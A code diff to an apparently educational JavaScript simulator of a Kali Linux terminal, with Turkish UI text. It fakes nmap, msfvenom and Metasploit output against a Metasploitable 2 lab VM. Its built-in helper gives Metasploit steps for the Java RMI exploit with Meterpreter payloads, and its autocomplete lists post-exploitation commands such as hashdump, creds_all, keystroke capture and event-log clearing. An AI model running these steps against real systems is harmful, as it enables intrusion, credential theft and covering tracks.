+            if (lower.startsWith('ls')) return `<pre style="color:#e2e8f0;font-size:11.5px;">total 16\ndrwx------  4 root root 4096 Nov 20 14:15 .\ndrwxr-xr-x 21 root root 4096 Apr 10  2008 ..\n-rw-r--r--  1 root root   98 Nov 20 14:15 lab_flag.txt\ndrwxr-xr-x  2 root root 4096 Nov 20 14:12 .ssh</pre>`;
+            if (lower === 'ip a' || lower === 'ifconfig') {
+                return `<pre style="color:#a7f3d0;font-size:11.5px;">eth0      Link encap:Ethernet  HWaddr 00:0c:29:4f:8e:12
+          inet addr:${esc(state.msfRhost)}  Bcast:${esc(state.msfRhost.replace(/\.\d+$/, '.255'))}  Mask:255.255.255.0
+          UP BROADCAST RUNNING MULTICAST  MTU:1500  Metric:1</pre>`;
+            }
+            if (lower === 'cat /etc/issue') return `<span style="color:#fde047;">Ubuntu 8.04 \\n \\l (Metasploitable 2 Vulnerable Lab VM)</span>`;
+            if (lower.includes('lab_flag.txt')) return `<span style="color:#fde047;font-weight:800;">LFL{metasploitable2_java_rmi_1099_meterpreter_master}</span>`;
+            if (lower === 'cat /etc/passwd') return `<pre style="color:#a7f3d0;font-size:11.5px;">root:x:0:0:root:/root:/bin/bash\nmsfadmin:x:1000:1000:msfadmin,,,:/home/msfadmin:/bin/bash\nservice:x:1002:1002:,,,:/home/service:/bin/bash</pre>`;
+            return `<span style="color:#94a3b8;">root@metasploitable:/# ${esc(cmd)} -> tamamlandı ('whoami', 'id', 'uname -a', 'ls -la', 'exit' deneyin)</span>`;
         }
 
         if (state.mode === 'mysql') {
@@ -542,13 +877,14 @@
         if (bin === 'msfconsole') {
             state.mode = 'msf';
             state.msfModule = null;
+            state.msfFullModule = null;
             updatePromptUI();
             return `<pre style="color:#f87171;font-family:var(--font-mono);font-size:11.5px;line-height:1.4;">
   =[ <span style="color:#fde047;font-weight:800;">metasploit v6.4.12-dev</span>                          ]
 + -- --=[ 2420 exploits - 1245 auxiliary - 432 post       ]
 + -- --=[ 1468 payloads - 47 encoders - 11 nops           ]
 
-<span style="color:#34d399;">msf6 > type 'help' or 'search <module>'</span></pre>`;
+<span style="color:#34d399;">msf6 &gt; type 'help', 'search java_rmi' or 'use exploit/multi/misc/java_rmi_server'</span></pre>`;
         }
 
         if (bin === 'mysql' || bin === 'psql' || bin === 'sqlite3') {
@@ -572,49 +908,66 @@ Type 'SHOW TABLES;', 'SELECT * FROM operators;', or 'exit' to quit.</pre>`;
 
         if (bin === 'nmap') {
             const target = tokens.slice(1).find(x => !x.startsWith('-') && !/^\d+(,\d+)*$/.test(x)) || '10.10.1.5';
+            if (tokens.includes('-sn')) {
+                const netPrefix = target.replace(/\/\d+$/, '').replace(/\.\d+$/, '');
+                return `<pre style="color:#7dd3fc;font-size:11.5px;line-height:1.45;">Starting Nmap 7.95 ( https://nmap.org ) at ${full} EEST
+Nmap scan report for gateway.vmnet (${esc(netPrefix)}.1)
+Host is up (0.00042s latency).
+MAC Address: 00:50:56:c0:00:08 (VMware Virtual Switch)
+Nmap scan report for metasploitable.localdomain (${esc(netPrefix)}.5)
+Host is up (0.00084s latency).
+MAC Address: 00:0C:29:4F:8E:12 (VMware Virtual NIC - Metasploitable 2)
+Nmap scan report for Sunny-Kali (${esc(netPrefix)}.105)
+Host is up.
+Nmap done: 256 IP addresses (3 hosts up) scanned in 1.${rand(42,95)} seconds</pre>`;
+            }
             const portArg = getFlag(tokens, '-p');
-            const ports = portArg ? portArg.split(',').slice(0, 10) : ['21', '22', '53', '80', '443', '3306', '6379', '8080'];
+            const ports = portArg ? portArg.split(',').slice(0, 12) : ['21', '22', '53', '80', '443', '445', '1099', '3306', '6379', '8080'];
             const svcMap = {
-                '21': 'ftp        vsftpd 3.0.5 (Anonymous FTP allowed)',
-                '22': 'ssh        OpenSSH 9.6p1 Ubuntu (protocol 2.0)',
-                '25': 'smtp       Postfix smtpd',
-                '53': 'domain     ISC BIND 9.18.24',
-                '80': 'http       nginx 1.24.0 (Title: LFL Cyber Portal)',
-                '443': 'ssl/http   nginx 1.24.0 (TLSv1.3 | CN=api.internal.corp)',
-                '3306': 'mysql      MySQL 8.0.39-Ubuntu',
-                '5432': 'postgresql PostgreSQL DB 16.2',
-                '6379': 'redis      Redis key-value store 7.2.4',
-                '8080': 'http-proxy Jetty 11.0.20 (Admin Console)'
+                '21': 'ftp         vsftpd 2.3.4',
+                '22': 'ssh         OpenSSH 4.7p1 Debian 8ubuntu1 (protocol 2.0)',
+                '23': 'telnet      Linux telnetd',
+                '25': 'smtp        Postfix smtpd',
+                '53': 'domain      ISC BIND 9.4.2',
+                '80': 'http        Apache httpd 2.2.8 ((Ubuntu) DAV/2)',
+                '139': 'netbios-ssn Samba smbd 3.X - 4.X (workgroup: WORKGROUP)',
+                '443': 'ssl/http    nginx 1.24.0 (TLSv1.3 | CN=api.internal.corp)',
+                '445': 'netbios-ssn Samba smbd 3.0.20-Debian (workgroup: WORKGROUP)',
+                '1099': 'java-rmi    GNU Classpath grmiregistry',
+                '1524': 'bindshell   Metasploitable root shell',
+                '2121': 'ftp         ProFTPD 1.3.1',
+                '3306': 'mysql       MySQL 5.0.51a-3ubuntu5',
+                '5432': 'postgresql  PostgreSQL DB 8.3.0 - 8.3.7',
+                '6379': 'redis       Redis key-value store 7.2.4',
+                '8080': 'http        Apache Tomcat/Coyote JSP engine 1.1'
             };
+            const has1099 = ports.map(p => p.trim()).includes('1099');
             const portLines = ports.map(p => {
                 const portClean = p.trim();
-                const svc = svcMap[portClean] || 'unknown    custom-service';
+                const svc = svcMap[portClean] || 'unknown     custom-service';
                 return `${(portClean + '/tcp').padEnd(9, ' ')} <span style="color:#34d399;">open</span>  ${svc}`;
             }).join('\n');
+            const discLines = ports.slice(0, 4).map(p => `Discovered open port ${esc(p.trim())}/tcp on ${esc(target)}`).join('\n');
+            const rmiExtra = has1099
+                ? `\n| rmi-dumpregistry:\n|   jmxrmi\n|     javax.management.remote.rmi.RMIServerImpl_Stub`
+                : `\n|_http-server-header: Apache/2.2.8 (Ubuntu) DAV/2`;
+            const isScriptScan = tokens.includes('-sC') || lower.includes('smb-vuln-ms17-010') || lower.includes('--script');
+            const eternalExtra = isScriptScan
+                ? `\n\nHost script results:\n| smb-vuln-ms17-010:\n|   <span style="color:#f87171;font-weight:800;">VULNERABLE:</span>\n|   Remote Code Execution vulnerability in Microsoft SMBv1 servers (ms17-010)\n|     State: <span style="color:#f87171;font-weight:800;">VULNERABLE</span>\n|     IDs:  CVE:CVE-2017-0143\n|     Risk factor: HIGH\n|       A critical remote code execution vulnerability exists in Microsoft SMBv1\n|       servers (ms17-010 - EternalBlue).`
+                : '';
             return `<pre style="color:#7dd3fc;font-size:11.5px;line-height:1.45;">Starting Nmap 7.95 ( https://nmap.org ) at ${full} EEST
 NSE: Loaded 156 scripts for scanning.
 Initiating SYN Stealth Scan against ${esc(target)}
-Discovered open port 22/tcp on ${esc(target)}
-Discovered open port 80/tcp on ${esc(target)}
-Discovered open port 443/tcp on ${esc(target)}
-Initiating Service scan &amp; OS detection against ${esc(target)}
-Nmap scan report for api.internal.corp (${esc(target)})
+${discLines}
+Initiating Service scan (-sV) against ${esc(target)}
+Nmap scan report for ${has1099 ? 'metasploitable.localdomain' : 'api.internal.corp'} (${esc(target)})
 Host is up (0.00${rand(12, 68)}s latency).
-Not shown: ${1000 - ports.length} closed tcp ports (reset)
-PORT      STATE SERVICE    VERSION
-${portLines}
-|_http-server-header: nginx/1.24.0 (Ubuntu)
-|_ssl-date: TLS randomness does not represent time
-| ssh-hostkey:
-|   256 a4:91:c3:7f:82:10:4b:9e (ECDSA)
-MAC Address: ${randMac()} (VMware / LFL Virtual NIC)
-Device type: general purpose
-Running: Linux 5.X|6.X (Ubuntu 24.04)
-Network Distance: 1 hop
-TRACEROUTE (using port 443/tcp)
-1   0.${rand(21,89)} ms  ${esc(target)}
+${ports.length > 1 ? `Not shown: ${1000 - ports.length} closed tcp ports (reset)\n` : ''}PORT      STATE SERVICE     VERSION
+${portLines}${rmiExtra}${eternalExtra}
+MAC Address: 00:0C:29:4F:8E:12 (VMware Virtual NIC)
+Service Info: OS: Linux (Metasploitable 2 Lab); CPE: cpe:/o:linux:linux_kernel:2.6.24
 
-Nmap done: 1 IP address (1 host up) scanned in ${rand(2, 5)}.${rand(12, 88)} seconds</pre>`;
+Nmap done: 1 IP address (1 host up) scanned in ${rand(1, 4)}.${rand(12, 88)} seconds</pre>`;
         }
 
 
@@ -631,8 +984,10 @@ Nmap done: 1 IP address (1 host up) scanned in ${rand(2, 5)}.${rand(12, 88)} sec
             if (!q || q.includes('son') || q.includes('acikla') || q.includes('açıkla') || q.includes('bu ne') || q.includes('siradaki') || q.includes('sıradaki')) {
                 if (!last) {
                     reply = 'Henüz bir tarama veya komut çalıştırmadın. Önce <code>nmap</code>, <code>ffuf</code>, <code>sqlmap</code> veya <code>sudo bettercap</code> çalıştır; sonra bana <code>ai son çıktıyı açıkla</code> diye sor!';
+                } else if (last.includes('1099') || outP.includes('java-rmi')) {
+                    reply = 'Son <strong>Nmap</strong> taramasında hedefte <strong>Port 1099 (java-rmi / GNU Classpath grmiregistry)</strong> açık! Metasploitable 2 laboratuvarında doğrudan <strong>Meterpreter</strong> oturumu almak için:<br>1) <code>msfconsole</code><br>2) <code>use exploit/multi/misc/java_rmi_server</code><br>3) <code>set PAYLOAD java/meterpreter/reverse_tcp</code> (WSL2 arkasındaysan <code>bind_tcp</code>)<br>4) <code>set RHOSTS 10.10.1.5</code> &amp; <code>set LHOST 192.168.1.105</code><br>5) <code>exploit</code>';
                 } else if (last.includes('nmap') || last.includes('masscan')) {
-                    reply = 'Son <strong>Nmap</strong> taramasında hedefte <strong>22 (SSH)</strong>, <strong>80/443 (Web)</strong>, <strong>3306 (MySQL)</strong> ve <strong>8080 (Admin Console)</strong> açık görünüyor. Sıradaki en mantıklı adım:<br>1) Web dizinlerini bulmak için: <code>ffuf -u http://10.10.1.5/FUZZ -mc 200</code><br>2) SSH girişini test etmek için: <code>hydra</code>';
+                    reply = 'Son <strong>Nmap</strong> taramasında hedefte <strong>21 (FTP)</strong>, <strong>22 (SSH)</strong>, <strong>80 (Web)</strong>, <strong>445 (Samba)</strong> ve <strong>1099 (Java RMI)</strong> açık görünüyor. Sıradaki adım:<br>1) Web dizinleri için: <code>ffuf -u http://10.10.1.5/FUZZ -mc 200</code><br>2) Meterpreter labı için: <code>msfconsole</code>';
                 } else if (last.includes('ffuf') || last.includes('gobuster') || last.includes('nikto')) {
                     reply = 'Web taramasında <code>/admin</code>, <code>/api/v1</code> ve <code>backup.zip</code> gibi kritik yollar bulundu! Sıradaki adım: Parametrelerde SQL açığı aramak için <code>sqlmap -u http://10.10.1.5/item.php?id=1</code> çalıştırmak.';
                 } else if (last.includes('sqlmap')) {
@@ -642,6 +997,8 @@ Nmap done: 1 IP address (1 host up) scanned in ${rand(2, 5)}.${rand(12, 88)} sec
                 } else {
                     reply = `Son çalıştırdığın <code>${esc(state.lastCmd)}</code> komutu başarıyla tamamlandı. İleri keşif için <code>nmap</code>, web taraması için <code>ffuf</code> veya ağ dinleme için <code>sudo bettercap</code> deneyebilirsin.`;
                 }
+            } else if (q.includes('1099') || q.includes('rmi') || q.includes('meterpreter') || q.includes('metasploitable') || q.includes('wsl')) {
+                reply = '<strong>Metasploitable 2 Java RMI (Port 1099):</strong> <code>vsftpd (21)</code> ve <code>Samba (445)</code> genelde düz Command Shell verirken, <code>1099</code> portundaki Java RMI servisi <code>use exploit/multi/misc/java_rmi_server</code> modülüyle doğrudan gelişmiş <strong>Meterpreter</strong> oturumu açar. WSL2 sanal adaptörü arkasındaysan <code>reverse_tcp</code> yerine <code>java/meterpreter/bind_tcp</code> seçmelisin.';
             } else if (q.includes('nmap')) {
                 reply = '<strong>Nmap</strong>, bir sunucunun hangi kapılarının (portlarının) açık olduğunu ve arkada hangi yazılımların (nginx, ssh, mysql) çalıştığını bulan bir numaralı keşif aracıdır.';
             } else if (q.includes('bettercap') || q.includes('mitm')) {
@@ -667,9 +1024,33 @@ Nmap done: 1 IP address (1 host up) scanned in ${rand(2, 5)}.${rand(12, 88)} sec
             const chosen = setTermColor(arg);
             return `<span style="color:${chosen.hex || '#34d399'};">[🎨] Terminal yazı rengi güncellendi (BASIC &amp; EXPERT): ${chosen.label}</span>`;
         }
+        if (bin === 'hostname') {
+            return lower.includes('-i') ? `<span style="color:#34d399;">192.168.1.105</span>` : `<span style="color:#e2e8f0;">SUNNY</span>`;
+        }
+        if (bin === 'netdiscover') {
+            return `<pre style="color:#7dd3fc;font-size:11.5px;"> Currently scanning: 10.10.1.0/24   |   Screen View: Unique Hosts
+ 3 Captured ARP Req/Rep packets, from 3 hosts.   Total size: 180
+ _____________________________________________________________________________
+   IP            At MAC Address     Count     Len  MAC Vendor / Hostname
+ -----------------------------------------------------------------------------
+ 10.10.1.1       00:50:56:c0:00:08      1      60  VMware, Inc. (Gateway)
+ 10.10.1.5       00:0c:29:4f:8e:12      1      60  VMware, Inc. (Metasploitable 2)
+ 10.10.1.12      00:0c:29:7a:11:44      1      60  VMware, Inc. (WinServer-MS17-010)</pre>`;
+        }
         if (bin === 'id') return `<span style="color:#a7f3d0;">uid=1000(kali) gid=1000(kali) groups=1000(kali),27(sudo),142(wireshark)</span>`;
         if (bin === 'uname') return `<span style="color:#e2e8f0;">Linux SUNNY 6.8.11-amd64 #1 SMP PREEMPT_DYNAMIC Kali 6.8.11-1kali2 (2026-10-15) x86_64 GNU/Linux</span>`;
-        if (bin === 'ip') {
+        if (bin === 'ip' || bin === 'route' || bin === 'arp') {
+            const sub = (tokens[1] || '').toLowerCase();
+            if (bin === 'route' || sub === 'r' || sub.startsWith('route')) {
+                return `<pre style="color:#a7f3d0;font-size:11.5px;">default via 192.168.1.1 dev eth0 proto dhcp src 192.168.1.105 metric 100
+10.10.1.0/24 via 192.168.1.1 dev eth0 proto static metric 50 (VMware Lab Subnet)
+192.168.1.0/24 dev eth0 proto kernel scope link src 192.168.1.105 metric 100</pre>`;
+            }
+            if (bin === 'arp' || sub.startsWith('neigh')) {
+                return `<pre style="color:#7dd3fc;font-size:11.5px;">192.168.1.1 dev eth0 lladdr 00:50:56:c0:00:08 REACHABLE (Router / Default Gateway)
+10.10.1.5 dev eth0 lladdr 00:0c:29:4f:8e:12 STALE (Metasploitable 2 VM)
+192.168.1.42 dev eth0 lladdr ${randMac()} REACHABLE (LAN Switch Peer)</pre>`;
+            }
             return `<pre style="color:#a7f3d0;font-size:11.5px;">1: lo: &lt;LOOPBACK,UP,LOWER_UP&gt; mtu 65536 qdisc noqueue state UNKNOWN
     inet 127.0.0.1/8 scope host lo
 2: eth0: &lt;BROADCAST,MULTICAST,UP,LOWER_UP&gt; mtu 1500 qdisc fq_codel state UP
@@ -855,12 +1236,28 @@ New MAC:       <span style="color:#34d399;">${randMac()} (unknown)</span></pre>`
         }
 
         if (bin === 'msfvenom') {
+            if (lower.includes('-l payloads') || lower.includes('--list payloads')) {
+                return `<pre style="color:#7dd3fc;font-size:11.5px;">Framework Payloads (msfvenom lab):
+  windows/x64/meterpreter/reverse_tcp    Windows x64 Meterpreter Reverse TCP
+  linux/x64/meterpreter/reverse_tcp      Linux x64 Meterpreter Reverse TCP
+  java/meterpreter/reverse_tcp           Java Meterpreter Reverse TCP
+  java/meterpreter/bind_tcp              Java Meterpreter Bind TCP (WSL2 Uyumlu)
+  php/meterpreter_reverse_tcp            PHP Meterpreter Reverse TCP
+  cmd/unix/reverse_bash                  Unix Command Shell Reverse Bash</pre>`;
+            }
+            if (lower.includes('-l encoders') || lower.includes('--list encoders')) {
+                return `<pre style="color:#a7f3d0;font-size:11.5px;">Framework Encoders:
+  x86/shikata_ga_nai    excellent  Polymorphic XOR Additive Feedback Encoder
+  x64/xor_dynamic       normal     Dynamic key XOR Encoder
+  cmd/powershell_base64 excellent  Powershell Base64 Command Encoder</pre>`;
+            }
             const payload = getFlag(tokens, '-p') || 'linux/x64/meterpreter/reverse_tcp';
-            const fmt = getFlag(tokens, '-f') || (payload.includes('windows') ? 'exe' : 'elf');
+            const fmt = getFlag(tokens, '-f') || (payload.includes('windows') ? 'exe' : (payload.includes('java') ? 'jar' : 'elf'));
             const enc = getFlag(tokens, '-e') || 'x64/xor_dynamic';
             const lhost = (trimmed.match(/LHOST=([^\s]+)/i) || [])[1] || '192.168.1.105';
             const lport = (trimmed.match(/LPORT=([^\s]+)/i) || [])[1] || '4444';
-            return `<pre style="color:#f87171;font-size:11.5px;line-height:1.45;">[-] Selected Payload : ${esc(payload)}
+            return `<pre style="color:#f87171;font-size:11.5px;line-height:1.45;">[-] No platform was selected, choosing Msf::Module::Platform from payload
+[-] Selected Payload : ${esc(payload)}
 [-] LHOST / LPORT    : ${esc(lhost)}:${esc(lport)}
 [*] Attempting to encode payload with 1 iterations of ${esc(enc)}
 [+] ${esc(enc)} succeeded with size 218 bytes (iteration=0)
@@ -868,7 +1265,7 @@ New MAC:       <span style="color:#34d399;">${randMac()} (unknown)</span></pre>`
 "\\xfc\\x48\\x83\\xe4\\xf0\\xe8\\xc0\\x00\\x00\\x00\\x41\\x51\\x41\\x50\\x52"
 "\\x51\\x56\\x48\\x31\\xd2\\x65\\x48\\x8b\\x52\\x60\\x48\\x8b\\x52\\x18\\x48";</span>
 Payload size: 218 bytes | Format: ${esc(fmt)} | Final artifact: ${rand(310, 7400)} bytes
-<span style="color:#34d399;">[+] Payload üretildi: /home/kali/payload.${esc(fmt)} (SHA256: a94f${rand(1000,9999)}...e12c) — Dinlemek için: nc -lvnp ${esc(lport)}</span></pre>`;
+<span style="color:#34d399;">[+] Payload üretildi: /home/kali/payload.${esc(fmt)} (SHA256: a94f${rand(1000,9999)}...e12c) — Dinlemek için: msfconsole / nc -lvnp ${esc(lport)}</span></pre>`;
         }
 
         if ((bin === 'nc' || bin === 'ncat') && (lower.includes('-l') || lower.includes('4444'))) {
@@ -1723,7 +2120,27 @@ Purging configuration files for ${esc(pkgs.join(' '))} ...
             return ['net.probe on', 'net.probe off', 'net.show', 'arp.spoof on', 'net.sniff on', 'wifi.recon on', 'wifi.show', 'help', 'exit'].filter(c => c.startsWith(lower));
         }
         if (state.mode === 'msf') {
-            return ['search ', 'use exploit/windows/smb/ms17_010_eternalblue', 'show options', 'set RHOSTS ', 'exploit', 'run', 'help', 'exit'].filter(c => c.startsWith(lower));
+            return [
+                'search java_rmi',
+                'use exploit/multi/misc/java_rmi_server',
+                'set PAYLOAD java/meterpreter/reverse_tcp',
+                'set PAYLOAD java/meterpreter/bind_tcp',
+                'set RHOSTS 10.10.1.5',
+                'set LHOST 192.168.1.105',
+                'show options',
+                'show payloads',
+                'exploit',
+                'run',
+                'sessions -l',
+                'help',
+                'exit'
+            ].filter(c => c.toLowerCase().startsWith(lower));
+        }
+        if (state.mode === 'meterpreter') {
+            return ['sysinfo', 'getuid', 'getpid', 'getsystem', 'load kiwi', 'creds_all', 'hashdump', 'migrate 3912', 'ps', 'ifconfig', 'arp', 'netstat', 'run autoroute -s 10.10.2.0/24', 'run post/multi/recon/local_exploit_suggester', 'portfwd add -l 3389 -p 3389 -r 10.10.2.10', 'keyscan_start', 'keyscan_dump', 'download lab_flag.txt', 'upload linpeas.sh', 'screenshot', 'clearev', 'pwd', 'ls', 'shell', 'background', 'help', 'exit'].filter(c => c.startsWith(lower));
+        }
+        if (state.mode === 'msf_shell') {
+            return ['whoami', 'id', 'uname -a', 'hostname', 'ip a', 'ls -la', 'cat /etc/issue', 'exit'].filter(c => c.startsWith(lower));
         }
         if (state.mode === 'mysql') {
             return ['SHOW DATABASES;', 'SHOW TABLES;', 'SELECT * FROM operators;', 'exit'].filter(c => c.toLowerCase().startsWith(lower));
@@ -1740,7 +2157,39 @@ Purging configuration files for ${esc(pkgs.join(' '))} ...
         state.lastOutPlain = stripHtml(outHtml || '');
     }
 
+    function exportTabState() {
+        return {
+            mode: state.mode,
+            cwd: state.cwd,
+            msfModule: state.msfModule,
+            msfFullModule: state.msfFullModule,
+            msfPayload: state.msfPayload,
+            msfRhost: state.msfRhost,
+            msfRport: state.msfRport,
+            msfLhost: state.msfLhost,
+            msfLport: state.msfLport,
+            msfSessionOpen: state.msfSessionOpen
+        };
+    }
+
+    function importTabState(ts) {
+        const s = ts || {};
+        state.mode = s.mode || null;
+        state.cwd = s.cwd || '/home/kali';
+        state.msfModule = s.msfModule || null;
+        state.msfFullModule = s.msfFullModule || null;
+        state.msfPayload = s.msfPayload || null;
+        state.msfRhost = s.msfRhost || '10.10.1.5';
+        state.msfRport = s.msfRport || '1099';
+        state.msfLhost = s.msfLhost || '192.168.1.105';
+        state.msfLport = s.msfLport || '4444';
+        state.msfSessionOpen = !!s.msfSessionOpen;
+        updatePromptUI();
+    }
+
     global.KaliLiveEngine = {
+        exportTabState,
+        importTabState,
         handleActiveSubshell,
         handleVfsCommand,
         handleAptCommand,
